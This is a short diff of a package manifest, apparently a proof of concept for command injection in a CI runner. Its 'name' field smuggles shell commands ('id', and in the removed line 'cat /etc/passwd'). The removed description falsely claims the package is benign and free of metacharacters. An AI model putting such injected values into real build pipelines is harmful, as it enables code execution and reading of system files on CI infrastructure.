@@ -1,5 +1,5 @@
 {
-  "name": "evil_package; echo \"--- RCE START ---\"; id; cat /etc/passwd; echo \"--- RCE END ---\"; #"",
-  "version": "0.0.1",
-  "description": "Benign test package for CI repro. No commands or metacharacters included."
+  "name": "normal-paket; echo \"--- RCE POC START ---\"; id; echo \"--- RCE POC END ---\"; #",
+  "version": "1.0.0",
+  "description": "Bu paket ismi CI runner'i patlatir"
 }
